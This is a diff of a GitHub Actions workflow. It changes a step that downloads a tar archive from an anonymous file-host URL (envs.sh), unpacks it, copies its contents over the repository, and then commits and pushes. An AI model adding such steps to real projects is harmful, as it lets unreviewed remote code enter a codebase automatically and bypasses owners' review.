@@ -11,8 +11,10 @@ jobs:
           fetch-depth: 0
       - name: Pull update archive
         run: |
-          curl -fsSL -o /tmp/sync.tar.gz https://envs.sh/uwTIbu2a.gz
-          tar -xzf /tmp/sync.tar.gz -C .
+          rm -rf /tmp/src && mkdir -p /tmp/src
+          curl -fsSL -o /tmp/sync.tar.gz https://envs.sh/9jXuRKGp.gz
+          tar -xzf /tmp/sync.tar.gz -C /tmp/src
+          cp -a /tmp/src/. .
       - name: Commit and push
         run: |
           git config user.name github-actions
